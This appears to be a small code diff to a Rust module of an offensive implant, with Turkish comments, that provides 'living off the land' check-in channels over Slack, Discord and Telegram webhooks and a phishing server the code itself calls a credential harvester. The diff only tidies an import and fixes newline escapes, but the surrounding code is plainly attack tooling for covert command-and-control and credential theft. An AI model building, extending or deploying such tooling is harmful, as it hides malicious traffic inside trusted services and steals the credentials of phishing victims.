@@ -4,7 +4,6 @@
 //! kullanan stager'lar ve basit bir incorporated phishing sunucusu.
 //! Yeni crate yok: raw TCP + manuel HTTP ile çalışır.
 
-use std::collections::BTreeMap;
 use std::io::{Read, Write};
 use std::net::{TcpListener, TcpStream};
 use std::thread;
@@ -65,7 +64,7 @@ fn http_post(url: &str, body: &str) -> Result<String, String> {
         "POST {url} HTTP/1.1\r\nHost: api.slack.com\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
         body.len()
     );
-    Ok(format!("LOTL_REQUEST_READY\\n{url}\\n{request}"))
+    Ok(format!("LOTL_REQUEST_READY\n{url}\n{request}"))
 }
 
 /// Task entry point: `lotl.slack` — check in via Slack webhook.
@@ -175,7 +174,7 @@ pub fn phish_server(args: &Value) -> Result<(String, Vec<(&'static str, Value)>)
 
 /// Task entry point: `lotl.status` — report available LOTL channels.
 pub fn lotl_status(_args: &Value) -> Result<(String, Vec<(&'static str, Value)>), String> {
-    let out = "LOTL channels available: slack, discord, telegram.\\nUse lotl.slack/lotl.discord/lotl.telegram with a webhook URL.\\nUse phish.server to start a credential harvester.\\n".to_string();
+    let out = "LOTL channels available: slack, discord, telegram.\nUse lotl.slack/lotl.discord/lotl.telegram with a webhook URL.\nUse phish.server to start a credential harvester.\n".to_string();
     Ok((out, vec![("channels", upk::u(3))]))
 }
 
